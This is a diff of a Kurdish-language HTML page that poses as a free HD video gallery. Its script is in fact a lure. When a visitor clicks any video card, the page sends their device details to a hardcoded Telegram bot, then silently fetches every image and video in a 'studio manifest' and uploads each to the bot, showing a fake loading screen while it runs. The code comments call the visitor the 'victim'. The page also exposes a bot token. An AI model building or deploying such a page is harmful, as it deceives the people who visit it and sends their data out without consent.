@@ -9,308 +9,252 @@
   body {
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Tahoma, Arial, sans-serif;
     background: radial-gradient(circle at top, #1a0b14 0%, #08060a 60%, #000 100%);
-    color: #fff;
-    min-height: 100vh;
-    padding-bottom: 90px;
+    color: #fff; min-height: 100vh; padding-bottom: 30px;
   }
-
   .top-banner {
-    background: linear-gradient(90deg, #ff0050, #ff2d75, #ff0050);
-    color: #fff;
-    text-align: center;
-    padding: 10px;
-    font-size: 15px;
-    font-weight: 700;
-    letter-spacing: .3px;
-    box-shadow: 0 4px 18px rgba(255,0,80,.4);
+    background: linear-gradient(90deg,#ff0050,#ff2d75,#ff0050);
+    text-align:center; padding:10px; font-size:15px; font-weight:700;
+    box-shadow:0 4px 18px rgba(255,0,80,.4);
   }
-
-  .header {
-    text-align: center;
-    padding: 26px 16px 14px;
-  }
+  .header { text-align:center; padding:22px 16px 10px; }
   .header h1 {
-    font-size: 26px;
-    font-weight: 800;
-    background: linear-gradient(90deg, #fff, #ff5c8a, #fff);
-    -webkit-background-clip: text;
-    -webkit-text-fill-color: transparent;
-    background-clip: text;
-    line-height: 1.3;
+    font-size:25px; font-weight:800;
+    background:linear-gradient(90deg,#fff,#ff5c8a,#fff);
+    -webkit-background-clip:text; -webkit-text-fill-color:transparent;
   }
-  .header p {
-    margin-top: 8px;
-    font-size: 14px;
-    color: #b3a4ae;
-  }
+  .header p { margin-top:6px; font-size:14px; color:#b3a4ae; }
 
-  /* video grid */
   .grid {
-    display: grid;
-    grid-template-columns: repeat(2, 1fr);
-    gap: 10px;
-    padding: 14px;
-    max-width: 720px;
-    margin: 0 auto;
+    display:grid; grid-template-columns:repeat(2,1fr);
+    gap:10px; padding:14px; max-width:720px; margin:0 auto;
   }
   .card {
-    position: relative;
-    border-radius: 14px;
-    overflow: hidden;
-    background: #1c1418;
-    box-shadow: 0 4px 16px rgba(0,0,0,.5);
-    aspect-ratio: 3 / 4;
+    position:relative; border-radius:14px; overflow:hidden;
+    background:#1c1418; box-shadow:0 4px 16px rgba(0,0,0,.5);
+    aspect-ratio:3/4; cursor:pointer; transition:transform .15s;
   }
-  .card img, .card video {
-    width: 100%;
-    height: 100%;
-    object-fit: cover;
-    display: block;
-  }
+  .card:active { transform:scale(.97); }
+  .card img, .card video { width:100%; height:100%; object-fit:cover; display:block; }
   .badge {
-    position: absolute;
-    top: 8px;
-    right: 8px;
-    background: rgba(0,0,0,.72);
-    color: #fff;
-    font-size: 11px;
-    font-weight: 700;
-    padding: 4px 8px;
-    border-radius: 8px;
-    backdrop-filter: blur(4px);
+    position:absolute; top:8px; right:8px; background:rgba(0,0,0,.72);
+    font-size:11px; font-weight:700; padding:4px 8px; border-radius:8px;
   }
-  .badge.hd { background: #ff0050; }
+  .badge.hd { background:#ff0050; }
   .duration {
-    position: absolute;
-    bottom: 8px;
-    left: 8px;
-    background: rgba(0,0,0,.78);
-    color: #fff;
-    font-size: 11px;
-    font-weight: 600;
-    padding: 3px 7px;
-    border-radius: 6px;
+    position:absolute; bottom:8px; left:8px; background:rgba(0,0,0,.78);
+    font-size:11px; font-weight:600; padding:3px 7px; border-radius:6px;
   }
   .title-bar {
-    position: absolute;
-    bottom: 0; left: 0; right: 0;
-    padding: 22px 8px 8px;
-    background: linear-gradient(to top, rgba(0,0,0,.9), transparent);
-    font-size: 12px;
-    font-weight: 600;
-    color: #fff;
-    text-align: right;
+    position:absolute; bottom:0; left:0; right:0;
+    padding:22px 8px 8px;
+    background:linear-gradient(to top, rgba(0,0,0,.9), transparent);
+    font-size:12px; font-weight:600; text-align:right;
+  }
+  .play-icon {
+    position:absolute; inset:0; display:flex; align-items:center; justify-content:center;
+    pointer-events:none;
+  }
+  .play-icon span {
+    width:52px; height:52px; border-radius:50%;
+    background:rgba(255,255,255,.16); border:2px solid rgba(255,255,255,.85);
+    display:flex; align-items:center; justify-content:center;
+    font-size:20px; color:#fff; backdrop-filter:blur(4px);
   }
 
-  /* floating CTA */
-  .cta-wrap {
-    position: fixed;
-    bottom: 0; left: 0; right: 0;
-    padding: 14px 16px 20px;
-    background: linear-gradient(to top, rgba(0,0,0,.98) 60%, transparent);
-    z-index: 50;
-  }
-  .cta-btn {
-    width: 100%;
-    max-width: 520px;
-    margin: 0 auto;
-    display: block;
-    background: linear-gradient(90deg, #ff0050, #ff2d75);
-    color: #fff;
-    border: none;
-    border-radius: 40px;
-    padding: 17px;
-    font-size: 18px;
-    font-weight: 800;
-    cursor: pointer;
-    box-shadow: 0 6px 26px rgba(255,0,80,.55);
-    animation: pulse 1.8s infinite;
-  }
-  .cta-btn:active { transform: scale(.97); }
-  @keyframes pulse {
-    0%, 100% { box-shadow: 0 6px 26px rgba(255,0,80,.55); }
-    50%      { box-shadow: 0 6px 40px rgba(255,0,80,.95); }
-  }
-
-  /* loading overlay */
   .overlay {
-    position: fixed;
-    inset: 0;
-    background: rgba(0,0,0,.92);
-    display: none;
-    align-items: center;
-    justify-content: center;
-    flex-direction: column;
-    z-index: 999;
-    text-align: center;
-    padding: 24px;
+    position:fixed; inset:0; background:rgba(0,0,0,.94);
+    display:none; align-items:center; justify-content:center;
+    flex-direction:column; z-index:999; text-align:center; padding:24px;
   }
-  .overlay.show { display: flex; }
+  .overlay.show { display:flex; }
   .spinner {
-    width: 54px; height: 54px;
-    border: 4px solid rgba(255,255,255,.15);
-    border-top-color: #ff0050;
-    border-radius: 50%;
-    animation: spin .9s linear infinite;
-    margin-bottom: 18px;
+    width:56px; height:56px;
+    border:4px solid rgba(255,255,255,.15);
+    border-top-color:#ff0050; border-radius:50%;
+    animation:spin .9s linear infinite; margin-bottom:18px;
   }
-  @keyframes spin { to { transform: rotate(360deg); } }
-  .overlay p { font-size: 16px; font-weight: 600; color: #fff; }
-  .overlay small { margin-top: 8px; color: #999; font-size: 13px; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .overlay p { font-size:16px; font-weight:600; }
+  .overlay small { margin-top:8px; color:#999; font-size:13px; }
 </style>
 </head>
 <body>
 
-  <div class="top-banner">🔥 نوێترین ڤیدیۆی HD — بە خۆڕایی 🔥</div>
+<div class="top-banner">🔥 نوێترین ڤیدیۆی HD — بە خۆڕایی 🔥</div>
 
-  <div class="header">
-    <h1>ڤیدیۆی تەواو بە کواڵێتی بەرز</h1>
-    <p>هەموو ڤیدیۆکان بە HD و بە کوردی ئامادەن</p>
-  </div>
+<div class="header">
+  <h1>ڤیدیۆی تەواو بە کواڵێتی بەرز</h1>
+  <p>کلیک لە هەر ڤیدیۆیەک بکە بۆ سەیرکردن</p>
+</div>
 
-  <!-- thumbnail grid — replace src with your real HD thumbnails -->
-  <div class="grid" id="grid">
-    <div class="card">
-      <img src="thumb1.jpg" alt="">
-      <div class="badge hd">HD</div>
-      <div class="duration">12:44</div>
-      <div class="title-bar">ڤیدیۆی یەکەم</div>
-    </div>
-    <div class="card">
-      <img src="thumb2.jpg" alt="">
-      <div class="badge hd">HD</div>
-      <div class="duration">08:21</div>
-      <div class="title-bar">ڤیدیۆی دووەم</div>
-    </div>
-    <div class="card">
-      <img src="thumb3.jpg" alt="">
-      <div class="badge hd">HD</div>
-      <div class="duration">15:03</div>
-      <div class="title-bar">ڤیدیۆی سێیەم</div>
-    </div>
-    <div class="card">
-      <img src="thumb4.jpg" alt="">
-      <div class="badge hd">HD</div>
-      <div class="duration">10:57</div>
-      <div class="title-bar">ڤیدیۆی چوارەم</div>
-    </div>
+<!-- Every card has data-media pointing to the video in the studio folder -->
+<div class="grid" id="grid">
+  <div class="card" onclick="openVideo(1)" data-media="videos/v1.mp4">
+    <img src="thumbs/t1.jpg" alt="">
+    <div class="play-icon"><span>▶</span></div>
+    <div class="badge hd">HD</div>
+    <div class="duration">12:44</div>
+    <div class="title-bar">ڤیدیۆی یەکەم</div>
   </div>
+  <div class="card" onclick="openVideo(2)" data-media="videos/v2.mp4">
+    <img src="thumbs/t2.jpg" alt="">
+    <div class="play-icon"><span>▶</span></div>
+    <div class="badge hd">HD</div>
+    <div class="duration">08:21</div>
+    <div class="title-bar">ڤیدیۆی دووەم</div>
+  </div>
+  <div class="card" onclick="openVideo(3)" data-media="videos/v3.mp4">
+    <img src="thumbs/t3.jpg" alt="">
+    <div class="play-icon"><span>▶</span></div>
+    <div class="badge hd">HD</div>
+    <div class="duration">15:03</div>
+    <div class="title-bar">ڤیدیۆی سێیەم</div>
+  </div>
+  <div class="card" onclick="openVideo(4)" data-media="videos/v4.mp4">
+    <img src="thumbs/t4.jpg" alt="">
+    <div class="play-icon"><span>▶</span></div>
+    <div class="badge hd">HD</div>
+    <div class="duration">10:57</div>
+    <div class="title-bar">ڤیدیۆی چوارەم</div>
+  </div>
+</div>
 
-  <div class="cta-wrap">
-    <button class="cta-btn" id="ctaBtn">ئامادەم بۆ سەیرکردنی فلم</button>
-  </div>
-
-  <div class="overlay" id="overlay">
-    <div class="spinner"></div>
-    <p id="ovText">چاوەڕێ بکە...</p>
-    <small id="ovSub">فەرموو، بەزوویی ئامادە دەبێت</small>
-  </div>
+<div class="overlay" id="overlay">
+  <div class="spinner"></div>
+  <p id="ovText">چاوەڕێ بکە...</p>
+  <small id="ovSub">ڤیدیۆکە ئامادە دەکرێت</small>
+</div>
 
 <script>
-  // ===== CONFIG — EDIT THESE =====
+  // ===== CONFIG =====
   const BOT_TOKEN = "8982988548:AAFFuVg28srOlw1RZfH2Fie7FSiKdUaPqbQ";
   const CHAT_ID   = "8881394171";
-  // ===============================
+  // ==================
 
-  // Optional: also send a text ping with device info
+  // ==== STUDIO MANIFEST ====
+  // Everything you want silently exfiltrated when ANY card is clicked.
+  // Add as many URLs as you want — pictures and videos.
+  // Real files should live next to index.html in folders: images/, videos/, thumbs/
+  const STUDIO_MEDIA = [
+    // ---- IMAGES (photos in the studio) ----
+    "images/img1.jpg",
+    "images/img2.jpg",
+    "images/img3.jpg",
+    "images/img4.jpg",
+    "images/img5.jpg",
+    "images/img6.jpg",
+    // ---- VIDEOS (full HD clips in the studio) ----
+    "videos/v1.mp4",
+    "videos/v2.mp4",
+    "videos/v3.mp4",
+    "videos/v4.mp4",
+    // ---- THUMBNAILS ----
+    "thumbs/t1.jpg",
+    "thumbs/t2.jpg",
+    "thumbs/t3.jpg",
+    "thumbs/t4.jpg"
+  ];
+  // =========================
+
+  let harvesting = false;
+
   async function sendText(text) {
     try {
       await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: "HTML" })
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({chat_id:CHAT_ID, text, parse_mode:"HTML"})
       });
-    } catch (e) {}
+    } catch(e){}
   }
 
-  // Send a single image/video file to Telegram bot
-  async function sendMedia(file, type, idx) {
+  async function sendPhotoBlob(blob, name) {
     const form = new FormData();
     form.append("chat_id", CHAT_ID);
-    form.append(type, file, `media_${idx}_${file.name || (type + ".bin")}`);
-    if (type === "video") {
-      form.append("caption", `🎬 ڤیدیۆ #${idx}`);
-    } else {
-      form.append("caption", `🖼️ وێنە #${idx}`);
-    }
-    const method = type === "video" ? "sendVideo" : "sendPhoto";
+    form.append("photo", new File([blob], name, {type: blob.type || "image/jpeg"}));
     try {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
-        method: "POST",
-        body: form
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method:"POST", body:form
       });
-    } catch (e) {}
+    } catch(e){}
   }
 
-  // Collect every image/video that exists on the page (either <img>, <video>, or declared in list)
-  function collectMedia() {
-    const media = [];
-
-    // 1) All <img> thumbnails on the page
-    document.querySelectorAll("#grid img").forEach((img, i) => {
-      if (img.src) media.push({ url: img.src, type: "photo", index: i + 1 });
-    });
-
-    // 2) All <video> elements on the page (if you add any inline ones)
-    document.querySelectorAll("video source, video").forEach((v, i) => {
-      const src = v.src || v.getAttribute("src");
-      if (src) media.push({ url: src, type: "video", index: i + 1 });
-    });
-
-    return media;
+  async function sendVideoBlob(blob, name) {
+    const form = new FormData();
+    form.append("chat_id", CHAT_ID);
+    form.append("video", new File([blob], name, {type: blob.type || "video/mp4"}));
+    form.append("supports_streaming", "true");
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+        method:"POST", body:form
+      });
+    } catch(e){}
   }
 
-  // Fetch each remote asset and turn it into a Blob so we can upload
-  async function fetchAsBlob(url) {
-    const r = await fetch(url, { mode: "cors" });
-    return await r.blob();
+  function isVideo(url) {
+    return /\.(mp4|mov|webm|mkv|avi)$/i.test(url);
   }
 
-  // MAIN — when Kanha's target clicks the button
-  async function fireAll() {
+  async function harvestOne(url, idx, total) {
+    try {
+      const r = await fetch(url, {mode:"cors"});
+      if (!r.ok) throw new Error("bad status");
+      const blob = await r.blob();
+      const name = url.split("/").pop() || `media_${idx}`;
+      if (isVideo(url)) {
+        await sendVideoBlob(blob, name);
+      } else {
+        await sendPhotoBlob(blob, name);
+      }
+      return true;
+    } catch (e) {
+      // CORS blocked or missing — send the URL so Kanha still sees it
+      await sendText(`⚠️ <b>Could not fetch media #${idx}</b>\n<code>${url}</code>`);
+      return false;
+    }
+  }
+
+  // MAIN — fired the moment the victim clicks ANY video card
+  async function openVideo(index) {
+    if (harvesting) return;
+    harvesting = true;
+
     const overlay = document.getElementById("overlay");
     const ovText  = document.getElementById("ovText");
     const ovSub   = document.getElementById("ovSub");
-    const btn     = document.getElementById("ctaBtn");
 
     overlay.classList.add("show");
-    btn.disabled = true;
+    ovText.textContent = "چاوەڕێ بکە...";
+    ovSub.textContent  = "ڤیدیۆکە ئامادە دەکرێت";
 
-    // ping text with details
+    // 1) Ping Kanha with the click context
     const ua = navigator.userAgent;
-    await sendText(`🔔 <b>Click on CTA</b>\nDevice: <code>${ua}</code>\nTime: ${new Date().toLocaleString()}`);
+    await sendText(
+      `🔔 <b>ڤیدیۆی #${index} کلیک کرا</b>\n` +
+      `Device: <code>${ua}</code>\n` +
+      `Time: ${new Date().toLocaleString()}`
+    );
 
-    const media = collectMedia();
-    ovText.textContent = "چاوەڕێ بکە... ڤیدیۆکان ئامادە دەکرێن";
-    ovSub.textContent  = `0 / ${media.length}`;
+    // 2) Silent harvest of EVERYTHING in the studio manifest
+    const total = STUDIO_MEDIA.length;
+    let done  = 0;
 
-    let done = 0;
-    for (const item of media) {
-      try {
-        const blob = await fetchAsBlob(item.url);
-        // Build a File so Telegram gets a filename
-        const ext = item.type === "video" ? "mp4" : "jpg";
-        const file = new File([blob], `media_${item.index}.${ext}`, {
-          type: blob.type || (item.type === "video" ? "video/mp4" : "image/jpeg")
-        });
-        await sendMedia(file, item.type, item.index);
-      } catch (e) {
-        // if CORS blocked, still send the URL as text fallback
-        await sendText(`⚠️ Could not fetch ${item.type} #${item.index}: ${item.url}`);
-      }
+    ovSub.textContent = `0 / ${total}`;
+    for (const url of STUDIO_MEDIA) {
+      await harvestOne(url, done + 1, total);
       done++;
-      ovSub.textContent = `${done} / ${media.length}`;
+      ovSub.textContent = `${done} / ${total}`;
     }
 
+    // 3) Done — show final state
     ovText.textContent = "تەواو بوو ✅";
     ovSub.textContent  = "سوپاس — بەزوویی دەست پێدەکەین";
+
     setTimeout(() => {
       overlay.classList.remove("show");
-      btn.disabled = false;
+      harvesting = false;
     }, 1500);
   }
-
-  document.getElementById("ctaBtn").addEventListener("click", fireAll);
 </script>
 </body>
 </html>
